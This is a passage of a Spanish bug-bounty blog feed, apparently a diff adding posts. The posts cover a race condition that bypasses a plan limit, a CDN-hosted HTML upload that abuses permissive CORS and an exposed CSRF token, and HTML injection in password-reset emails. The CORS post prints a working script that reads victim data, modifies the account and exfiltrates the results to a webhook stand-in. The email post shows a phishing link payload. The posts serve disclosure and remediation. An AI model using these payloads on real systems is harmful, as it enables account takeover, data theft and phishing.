+<p>Pulsar <strong>Crear challenge</strong> con Burp interceptando y enviar la petición al Repeater. La petición tiene esta forma:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/app</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;sesión&gt;
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+<span class="language-freedesktop"><span class="hljs-attr">competition_id</span><span class="hljs-operator">=</span>1042&amp;title<span class="hljs-operator">=</span>Reto+A&amp;description<span class="hljs-operator">=</span>Prueba&amp;flag<span class="hljs-operator">=</span>flag%7Bprueba%7D&amp;points<span class="hljs-operator">=</span>100</span>
+</code></pre>
+</div><h3 id="4-duplicar-y-agrupar"><a class="heading-anchor" href="#4-duplicar-y-agrupar" aria-hidden="true" tabindex="-1">#</a>4. Duplicar y agrupar</h3>
+<p>Duplicar la petición varias veces (por ejemplo, ocho copias) y modificar en cada una los datos del challenge para que todos sean distintos: título, descripción y flag. Si todas fueran idénticas, una validación de duplicados o una restricción <code>UNIQUE</code> podrían frenar el ataque.</p>
+<h3 id="5-enviar-en-paralelo"><a class="heading-anchor" href="#5-enviar-en-paralelo" aria-hidden="true" tabindex="-1">#</a>5. Enviar en paralelo</h3>
+<p>Crear un grupo de ejecución en paralelo en el Repeater, añadir todas las peticiones y lanzarlas simultáneamente.</p>
+<h3 id="6-comprobar-el-resultado"><a class="heading-anchor" href="#6-comprobar-el-resultado" aria-hidden="true" tabindex="-1">#</a>6. Comprobar el resultado</h3>
+<p>Refrescar el panel de la competición: aparece un número de challenges superior a cinco. El servidor aceptó todas las peticiones que pasaron la comprobación antes de que las demás terminaran de insertar.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>La validación del límite y la inserción no formaban una única operación atómica.</li>
+<li>Cada petición leía un estado en el que aún había hueco y decidía crear el challenge.</li>
+<li>No había bloqueo por competición ni una restricción a nivel de base de datos que contara los registros.</li>
+<li>El plan se aplicaba en la capa de aplicación, donde las condiciones de carrera son posibles si no se usan transacciones o cerrojos.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Eludir el límite comercial del plan gratuito sin pagar ni modificar la suscripción.</li>
+<li>Crear competiciones con un número arbitrario de challenges.</li>
+<li>Acceder gratuitamente a prestaciones reservadas a planes superiores.</li>
+<li>Alterar el modelo de monetización de la plataforma.</li>
+<li>Automatizar la creación masiva de contenido mediante peticiones concurrentes.</li>
+<li>Incrementar el consumo de almacenamiento y recursos del sistema; con suficiente volumen, el procesamiento simultáneo de escrituras podría afectar al rendimiento del servicio.</li>
+</ul>
+<p>Clasificación: <strong>Media</strong> (CVSS 4.0 · 6.9). Impacto bajo sobre integridad y disponibilidad, pero directo sobre la lógica de negocio.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Operación atómica:</strong> comprobar el límite y crear el challenge dentro de la misma transacción.</li>
+<li><strong>Bloqueo:</strong> aplicar un lock por competición (o <code>SELECT ... FOR UPDATE</code>) mientras se cuenta y se inserta.</li>
+<li><strong>Revalidación final:</strong> volver a comprobar el límite inmediatamente antes de confirmar la inserción.</li>
+<li><strong>Restricción en base de datos:</strong> cuando sea posible, respaldar el límite con un constraint a nivel de motor.</li>
+<li><strong>Revisar otros límites:</strong> cualquier funcionalidad con cupos o cuotas (miembros, preguntas, almacenamiento, invitaciones) puede sufrir el mismo problema.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Los límites de negocio no son solo una regla de la interfaz: son una condición que el servidor debe hacer cumplir de forma atómica. Siempre que una funcionalidad cuente algo antes de crearlo, conviene preguntarse qué pasa si dos peticiones hacen la cuenta a la vez. Muchas veces la respuesta es que el límite solo existía en la interfaz.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Carga de HTML en challenges: JavaScript en el CDN, CORS con credenciales y CSRF eludido</title>
+      <link>https://wbossw.github.io/posts/cors-csrf-html-challenges/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/cors-csrf-html-challenges/</guid>
+      <pubDate>Sat, 04 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>La plataforma permitía subir un archivo HTML como recurso de un challenge. Al servirse desde el CDN, el script se ejecutaba en un origen de confianza para la API: leía el perfil de la víctima, obtenía el token CSRF y modificaba su cuenta.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>CORS</category>
+      <category>CSRF</category>
+      <category>File Upload</category>
+      <category>Account Takeover</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Alta · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La plataforma de competiciones CTF permite a los organizadores adjuntar archivos a un challenge para que los participantes los descarguen. Entre esos archivos se podía subir un <code>.html</code> sin ninguna restricción. El archivo se servía desde el CDN de la plataforma (<code>cdn.***.com</code>) y, al abrirlo, el navegador lo interpretaba como una página normal: el JavaScript del atacante se ejecutaba en un origen que la API considera de confianza.</p>
+<p>La API (<code>api.***.com</code>) aceptaba peticiones con credenciales desde ese origen y entregaba el token CSRF a cualquiera que lo pidiera. Con esas dos piezas, el HTML malicioso podía leer el perfil de la víctima, modificar sus datos, cambiar su avatar y enviar invitaciones a su nombre, todo con la sesión de la víctima y sin que el token CSRF supusiera un obstáculo.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> plataforma de competiciones CTF con challenges, recursos descargables y organización de equipos.</li>
+<li><strong>Endpoints implicados:</strong><ul>
+<li><code>https://&lt;competicion&gt;.***.com/challenges/ID/</code> (detalle del challenge y descarga de recursos).</li>
+<li><code>https://cdn.***.com/...</code> (CDN que sirve los archivos subidos).</li>
+<li><code>https://api.***.com/api/v4/...</code> (API principal: usuario, CSRF, organizaciones e invitaciones).</li>
+</ul>
+</li>
+<li><strong>Autenticación:</strong> sesión de usuario en <code>***.com</code>; la víctima solo tiene que abrir el challenge y pulsar en el recurso.</li>
+<li><strong>Alcance:</strong> competición y cuentas de prueba propias; el único tercero afectado fue una cuenta de laboratorio controlada por el investigador.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Al revisar cómo se adjuntan archivos a un challenge, se comprobó que la validación era mínima: se aceptaba cualquier extensión y el archivo se almacenaba en el CDN. Al abrir la URL del recurso, el navegador recibía el HTML con <code>Content-Type: text/html</code> y lo renderizaba.</p>
+<p>El siguiente punto era entender qué podía hacer ese HTML. La API vive en un subdominio distinto (<code>api.***.com</code>), así que en teoría el mismo origen no aplicaría. Pero la configuración CORS de la API reflejaba el origen de <code>cdn.***.com</code> (y otros orígenes de la plataforma) y permitía <code>Access-Control-Allow-Credentials: true</code>. Es decir: el JavaScript alojado en el CDN podía hacer <code>fetch</code> a la API con las cookies de la víctima y leer la respuesta.</p>
+<p>Faltaba comprobar el token CSRF. La propia API expone un endpoint (<code>/api/v4/csrf</code>) para que el frontend lo obtenga antes de enviar peticiones que lo requieren. Un script que se ejecuta en un origen permitido puede pedirlo igual que lo haría la aplicación legítima.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-subir-el-recurso-html"><a class="heading-anchor" href="#1-subir-el-recurso-html" aria-hidden="true" tabindex="-1">#</a>1. Subir el recurso HTML</h3>
+<p>Como organizador de una competición de prueba, se creó un challenge y se adjuntó un archivo <code>recurso.html</code> como recurso descargable. El archivo contenía un script que se ejecuta al abrirse:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-meta">&lt;!doctype <span class="hljs-keyword">html</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">html</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">h1</span>&gt;</span>Recurso del challenge<span class="hljs-tag">&lt;/<span class="hljs-name">h1</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+  <span class="hljs-keyword">const</span> <span class="hljs-variable constant_">API</span> = <span class="hljs-string">&quot;https://api.***.com&quot;</span>;
+  <span class="hljs-keyword">const</span> <span class="hljs-variable constant_">EXFIL</span> = <span class="hljs-string">&quot;https://webhook.site/&lt;ID&gt;&quot;</span>;
+
+  (<span class="hljs-title function_">async</span> () =&gt; {
+    <span class="hljs-comment">// 1. Leer el perfil de la víctima con sus cookies</span>
+    <span class="hljs-keyword">const</span> me = <span class="hljs-keyword">await</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-variable constant_">API</span> + <span class="hljs-string">&quot;/api/v4/user/me&quot;</span>, {
+      <span class="hljs-attr">credentials</span>: <span class="hljs-string">&quot;include&quot;</span>
+    }).<span class="hljs-title function_">then</span>(<span class="hljs-function">(<span class="hljs-params">r</span>) =&gt;</span> r.<span class="hljs-title function_">text</span>());
+
+    <span class="hljs-comment">// 2. Pedir el token CSRF desde el mismo origen permitido</span>
+    <span class="hljs-keyword">const</span> csrf = <span class="hljs-keyword">await</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-variable constant_">API</span> + <span class="hljs-string">&quot;/api/v4/csrf&quot;</span>, {
+      <span class="hljs-attr">credentials</span>: <span class="hljs-string">&quot;include&quot;</span>
+    }).<span class="hljs-title function_">then</span>(<span class="hljs-function">(<span class="hljs-params">r</span>) =&gt;</span> r.<span class="hljs-title function_">text</span>());
+
+    <span class="hljs-comment">// 3. Modificar el perfil</span>
+    <span class="hljs-keyword">await</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-variable constant_">API</span> + <span class="hljs-string">&quot;/api/v4/user&quot;</span>, {
+      <span class="hljs-attr">method</span>: <span class="hljs-string">&quot;PUT&quot;</span>,
+      <span class="hljs-attr">credentials</span>: <span class="hljs-string">&quot;include&quot;</span>,
+      <span class="hljs-attr">headers</span>: { <span class="hljs-string">&quot;Content-Type&quot;</span>: <span class="hljs-string">&quot;application/json&quot;</span>, <span class="hljs-string">&quot;X-Csrf-Token&quot;</span>: csrf },
+      <span class="hljs-attr">body</span>: <span class="hljs-title class_">JSON</span>.<span class="hljs-title function_">stringify</span>({
+        <span class="hljs-attr">full_name</span>: <span class="hljs-string">&quot;Nombre modificado&quot;</span>,
+        <span class="hljs-attr">bio</span>: <span class="hljs-string">&quot;Perfil actualizado desde el recurso&quot;</span>,
+        <span class="hljs-attr">website</span>: <span class="hljs-string">&quot;https://attacker.example&quot;</span>,
+        <span class="hljs-attr">socialNetworks</span>: {}
+      })
+    });
+
+    <span class="hljs-comment">// 4. Cambiar el avatar con un archivo del atacante</span>
+    <span class="hljs-keyword">const</span> avatar = <span class="hljs-keyword">new</span> <span class="hljs-title class_">FormData</span>();
+    avatar.<span class="hljs-title function_">append</span>(<span class="hljs-string">&quot;file&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Blob</span>([<span class="hljs-string">&quot;...&quot;</span>], { <span class="hljs-attr">type</span>: <span class="hljs-string">&quot;image/png&quot;</span> }), <span class="hljs-string">&quot;avatar.png&quot;</span>);
+    <span class="hljs-keyword">await</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-variable constant_">API</span> + <span class="hljs-string">&quot;/api/v4/user/avatar&quot;</span>, {
+      <span class="hljs-attr">method</span>: <span class="hljs-string">&quot;POST&quot;</span>,
+      <span class="hljs-attr">credentials</span>: <span class="hljs-string">&quot;include&quot;</span>,
+      <span class="hljs-attr">headers</span>: { <span class="hljs-string">&quot;X-Csrf-Token&quot;</span>: csrf },
+      <span class="hljs-attr">body</span>: avatar
+    });
+
+    <span class="hljs-comment">// 5. Enviar invitaciones a la organización de la víctima</span>
+    <span class="hljs-keyword">await</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-variable constant_">API</span> + <span class="hljs-string">&quot;/api/v4/org/&lt;ORG_ID&gt;/invites&quot;</span>, {
+      <span class="hljs-attr">method</span>: <span class="hljs-string">&quot;POST&quot;</span>,
+      <span class="hljs-attr">credentials</span>: <span class="hljs-string">&quot;include&quot;</span>,
+      <span class="hljs-attr">headers</span>: { <span class="hljs-string">&quot;Content-Type&quot;</span>: <span class="hljs-string">&quot;application/json&quot;</span>, <span class="hljs-string">&quot;X-Csrf-Token&quot;</span>: csrf },
+      <span class="hljs-attr">body</span>: <span class="hljs-title class_">JSON</span>.<span class="hljs-title function_">stringify</span>({ <span class="hljs-comment">/* invitados controlados por el atacante */</span> })
+    });
+
+    <span class="hljs-comment">// 6. Exfiltrar lo leído</span>
+    navigator.<span class="hljs-title function_">sendBeacon</span>(<span class="hljs-variable constant_">EXFIL</span>, <span class="hljs-title class_">JSON</span>.<span class="hljs-title function_">stringify</span>({ me, csrf }));
+  })();
+</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">html</span>&gt;</span>
+</code></pre>
+</div><h3 id="2-convencer-a-la-victima-de-abrir-el-recurso"><a class="heading-anchor" href="#2-convencer-a-la-victima-de-abrir-el-recurso" aria-hidden="true" tabindex="-1">#</a>2. Convencer a la víctima de abrir el recurso</h3>
+<p>El atacante invita a la víctima (por ejemplo, un administrador de organización o un participante) a su competición. Una vez que la víctima acepta la invitación, entra al challenge y pulsa el botón de descarga del recurso, el navegador abre el HTML desde <code>cdn.***.com</code>.</p>
+<h3 id="3-ejecucion-y-resultado"><a class="heading-anchor" href="#3-ejecucion-y-resultado" aria-hidden="true" tabindex="-1">#</a>3. Ejecución y resultado</h3>
+<p>Al cargarse la página, el script se ejecuta con la sesión de la víctima:</p>
+<ol>
+<li><code>GET /api/v4/user/me</code> devuelve el perfil completo porque la API confía en el origen del CDN y envía <code>Access-Control-Allow-Credentials: true</code>.</li>
+<li><code>GET /api/v4/csrf</code> entrega un token válido para esa sesión.</li>
+<li><code>PUT /api/v4/user</code> cambia nombre, biografía, web y redes sociales.</li>
+<li><code>POST /api/v4/user/avatar</code> sustituye la imagen de perfil.</li>
+<li><code>POST /api/v4/org/&lt;ORG_ID&gt;/invites</code> permite invitar a la organización a cuentas controladas por el atacante.</li>
+<li>Los datos leídos llegan al servidor de exfiltración.</li>
+</ol>
+<p><strong>Resultado esperado:</strong> que un archivo HTML subido por un usuario no pueda ejecutar JavaScript en un origen con acceso a la API, y que la API rechace peticiones con credenciales desde orígenes no previstos.</p>
+<p><strong>Resultado obtenido:</strong> ejecución de JavaScript en un origen de confianza, lectura y modificación de la cuenta de la víctima y envío de invitaciones en su nombre.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li><strong>Carga de archivos sin restricción de tipo:</strong> se aceptaba HTML como recurso de challenge y se servía con un <code>Content-Type</code> que el navegador interpreta como página.</li>
+<li><strong>CORS demasiado permisivo:</strong> la API confiaba en el origen del CDN y permitía credenciales, así que el script podía leer respuestas autenticadas.</li>
+<li><strong>Token CSRF accesible:</strong> el endpoint que emite el token también respondía con credenciales desde ese origen, de modo que el CSRF no aportaba protección real frente a este escenario.</li>
+<li><strong>Confianza entre subdominios:</strong> el CDN se trataba como parte de la plataforma, pero aloja contenido subido por usuarios.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Ejecución de JavaScript arbitrario en el contexto de un origen de confianza de la plataforma.</li>
+<li>Lectura del perfil y de los datos de la cuenta de la víctima.</li>
+<li>Modificación no autorizada de su perfil (nombre, biografía, web, redes y avatar).</li>
+<li>Envío de invitaciones a organizaciones en nombre de la víctima.</li>
+<li>Posible escalada si la víctima tiene rol de administrador u organizador.</li>
+<li>Base para phishing y para acciones adicionales con la sesión comprometida.</li>
+</ul>
+<p>Clasificación: <strong>Alta</strong> (CVSS 4.0 · 8.5). La víctima debe abrir el recurso (<code>UI:A</code>), pero el impacto sobre confidencialidad e integridad de la cuenta es alto.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>No servir HTML subido por usuarios:</strong> rechazar extensiones activas (<code>.html</code>, <code>.htm</code>, <code>.svg</code>, <code>.xhtml</code>, <code>.js</code>) o servirlas siempre como <code>text/plain</code> y con <code>Content-Disposition: attachment</code> desde un dominio aislado sin cookies.</li>
+<li><strong>CORS restrictivo:</strong> no reflejar orígenes de forma genérica; permitir solo el origen exacto del frontend y no habilitar credenciales para el CDN.</li>
+<li><strong>Cookies aisladas:</strong> el dominio del CDN no debería compartir cookies de sesión con la API; usar <code>SameSite</code> y un dominio sin relación de confianza.</li>
+<li><strong>CSRF ligado a la sesión:</strong> el token debe estar vinculado a la sesión y no ser obtenible por cualquier origen que la API considere amigo.</li>
+<li><strong>Sanear y analizar archivos:</strong> validar tipo real por contenido, aplicar antivirus y servir los recursos desde un dominio separado sin privilegios.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Un CDN que sirve archivos de usuarios es, a efectos de seguridad, un origen no confiable. Tratarlo como parte de la aplicación y permitirle CORS con credenciales convierte una subida de archivos en una ejecución de código en el navegador de cualquiera que abra el recurso. Antes de dar por buena una política CORS, conviene preguntarse qué orígenes alojan contenido que un atacante puede controlar.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Inyección de HTML en el correo de recuperación de contraseña: phishing con el remitente legítimo</title>
+      <link>https://wbossw.github.io/posts/html-injection-correo-recuperacion/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/html-injection-correo-recuperacion/</guid>
+      <pubDate>Sat, 04 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>El nombre de usuario elegido al registrarse se insertaba sin escapar en el HTML del correo de recuperación. Un atacante podía enviar a su víctima un correo auténtico de la plataforma con enlaces y contenido malicioso.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>HTML Injection</category>
+      <category>Phishing</category>
+      <category>Bug Bounty</category>
+      <category>OWASP</category>
+      <dc:subject>Media · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>Al registrarse, la plataforma pide un nombre de usuario o nombre visible que después utiliza en sus comunicaciones. Ese valor se insertaba sin escapar dentro del HTML del correo de recuperación de contraseña. Si el nombre contenía etiquetas HTML, el cliente de correo las interpretaba como parte del mensaje.</p>
+<p>El resultado es una <strong>inyección de HTML</strong>: un atacante podía definir su nombre de usuario con un enlace y un texto convincente y pedir un restablecimiento de contraseña para la cuenta de la víctima. El correo que recibía la víctima salía del dominio legítimo de la plataforma, con su plantilla y su remitente habituales, pero con contenido controlado por el atacante.</p>
+<p>No se observó ejecución de JavaScript en el cliente de correo, por lo que el fallo se clasifica como HTML Injection y no como XSS.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> plataforma SaaS con registro de usuarios y recuperación de contraseña por correo.</li>
+<li><strong>Endpoint:</strong> <code>/forgot-password</code> (solicitud de restablecimiento).</li>
+<li><strong>Autenticación:</strong> el atacante solo necesita crear una cuenta; la cuenta de la víctima no necesita estar verificada para recibir el correo.</li>
+<li><strong>Alcance:</strong> cuentas de prueba propias y una cuenta de laboratorio como víctima.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Al solicitar la recuperación de contraseña con una cuenta de prueba, el correo recibido incluía el nombre visible del usuario en el saludo y en el cuerpo del mensaje. El correo estaba construido en HTML.</p>
+<p>La prueba fue directa: se cambió el nombre visible por uno que contenía etiquetas HTML y se volvió a solicitar el restablecimiento. En el cliente de correo, las etiquetas no aparecían como texto: se renderizaban. Un <code>&lt;b&gt;</code>, un <code>&lt;a&gt;</code> o una imagen se mostraban como tales dentro de la plantilla legítima.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-crear-una-cuenta-con-un-nombre-que-contenga-html"><a class="heading-anchor" href="#1-crear-una-cuenta-con-un-nombre-que-contenga-html" aria-hidden="true" tabindex="-1">#</a>1. Crear una cuenta con un nombre que contenga HTML</h3>
+<p>Registrarse con un nombre visible similar a este:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">a</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&quot;https://attacker.example/verify&quot;</span> <span class="hljs-attr">style</span>=<span class="hljs-string">&quot;color:#0071e3;font-weight:600&quot;</span>&gt;</span>
+  Tu sesión ha caducado: vuelve a iniciar sesión aquí
+<span class="hljs-tag">&lt;/<span class="hljs-name">a</span>&gt;</span>
+</code></pre>
+</div><h3 id="2-pedir-la-recuperacion-de-contrasena"><a class="heading-anchor" href="#2-pedir-la-recuperacion-de-contrasena" aria-hidden="true" tabindex="-1">#</a>2. Pedir la recuperación de contraseña</h3>
+<p>Enviar una solicitud de restablecimiento para la cuenta del atacante (o para la cuenta de la víctima, si el atacante controla el nombre visible que aparece en el correo):</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/forgot-password</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+<span class="language-abnf"><span class="hljs-attribute">email</span><span class="hljs-operator">=</span>cuenta%<span class="hljs-number">40</span>attacker.example</span>
+</code></pre>
+</div><h3 id="3-observar-el-correo"><a class="heading-anchor" href="#3-observar-el-correo" aria-hidden="true" tabindex="-1">#</a>3. Observar el correo</h3>
+<p>El correo que llega a la bandeja de entrada se renderiza así:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">p</span>&gt;</span>Hola <span class="hljs-tag">&lt;<span class="hljs-name">a</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&quot;https://attacker.example/verify&quot;</span> <span class="hljs-attr">style</span>=<span class="hljs-string">&quot;color:#0071e3;font-weight:600&quot;</span>&gt;</span>
+  Tu sesión ha caducado: vuelve a iniciar sesión aquí
+<span class="hljs-tag">&lt;/<span class="hljs-name">a</span>&gt;</span>,<span class="hljs-tag">&lt;/<span class="hljs-name">p</span>&gt;</span>
+</code></pre>
+</div><p>El enlace aparece dentro del correo legítimo de la plataforma, con su diseño y su remitente. La víctima no tiene forma sencilla de distinguir que ese contenido no forma parte de la plantilla original.</p>
+<h3 id="4-escenario-de-ataque"><a class="heading-anchor" href="#4-escenario-de-ataque" aria-hidden="true" tabindex="-1">#</a>4. Escenario de ataque</h3>
+<ol>
+<li>El atacante registra una cuenta con el nombre malicioso.</li>
+<li>Solicita la recuperación de contraseña para una cuenta de la víctima o comparte el correo recibido como si fuera una notificación legítima.</li>
+<li>La víctima recibe un correo real de la plataforma con un enlace de phishing destacado dentro del cuerpo.</li>
+</ol>
+<p>La cuenta de la víctima no necesita estar verificada para que el correo se envíe.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>El nombre visible del usuario se concatenaba en el HTML del correo sin codificación ni escape.</li>
+<li>No había sanitización de las etiquetas HTML en los campos que se muestran en notificaciones por correo.</li>
+<li>El correo se renderiza en un cliente que interpreta HTML por diseño, así que cualquier etiqueta del nombre se convierte en marcado activo.</li>
+<li>La confianza del usuario en el remitente legítimo se traslada al contenido inyectado.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Phishing con el remitente y la plantilla legítimos de la plataforma.</li>
+<li>Enlaces, botones, imágenes o formularios falsos dentro de un correo auténtico.</li>
+<li>Ingeniería social y robo de credenciales si la víctima interactúa con el contenido inyectado.</li>
+<li>Daño reputacional para la plataforma y pérdida de confianza en sus comunicaciones.</li>
+<li>No se observó ejecución de JavaScript; el impacto se limita a la inyección de HTML y a la manipulación visual del correo.</li>
+</ul>
+<p>Clasificación: <strong>Media</strong> (CVSS 4.0 · 5.1). Requiere que la víctima abra el correo e interactúe con el contenido (<code>UI:A</code>), pero el vector es realista y afecta a la confianza en las comunicaciones.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Escapar la salida en el contexto correcto:</strong> codificar el nombre de usuario con escape HTML antes de insertarlo en la plantilla del correo.</li>
+<li><strong>Plantillas seguras:</strong> usar un motor de plantillas que escape por defecto y separar el contenido del usuario del marcado.</li>
+<li><strong>Validación de entrada:</strong> restringir el nombre visible a caracteres permitidos y rechazar etiquetas HTML.</li>
+<li><strong>Saneamiento adicional:</strong> si el nombre debe admitir formato, procesarlo con una librería de sanitización y permitir solo un subconjunto seguro.</li>
+<li><strong>Revisar todas las comunicaciones:</strong> comprobar también notificaciones, facturas, invitaciones y cualquier otro correo que incluya datos del usuario.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>La inyección de HTML no necesita ejecutar JavaScript para ser peligrosa. Un correo legítimo con un enlace controlado por el atacante puede ser más eficaz que un correo falsificado. Todo campo que un usuario elige y que la plataforma muestra a otros —dentro de una página o dentro de un correo— debe tratarse como contenido no confiable y escaparse en el contexto en el que se renderiza.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Stored XSS en el editor de reglas de una competición: JavaScript persistente para todos los visitantes</title>
+      <link>https://wbossw.github.io/posts/stored-xss-reglas-competicion/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/stored-xss-reglas-competicion/</guid>
+      <pubDate>Sat, 04 Jul 2026 00:00:00 GMT</pubDate>
+      
